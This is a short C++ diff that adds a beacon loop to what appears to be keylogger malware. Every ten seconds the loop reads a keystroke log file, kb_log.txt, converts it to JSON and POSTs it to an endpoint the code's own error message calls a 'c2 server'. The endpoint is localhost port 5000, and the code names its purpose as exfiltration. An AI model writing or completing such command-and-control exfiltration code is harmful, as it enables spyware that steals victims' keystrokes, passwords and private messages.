@@ -92,3 +92,16 @@ bool SendJsonPost(const std::wstring& host, INTERNET_PORT port, const std::wstri
 
     return bResults == TRUE;
 }
+
+void beaconLoop() {
+    while (true) {
+        for (int i = 0; i < 100; i++) {
+            std::this_thread::sleep_for(std::chrono::milliseconds(100));
+        }
+        std::string payloadToSend = txt2json(L"C:\\Users\\Public\\kb_log.txt");
+        bool rv = SendJsonPost(L"127.0.0.1", 5000, L"/result", payloadToSend);
+        if (!rv) {
+            std::cerr << "Failed to exfiltrate json data to c2 server endpoint /result" << std::endl;
+        }
+    }
+}
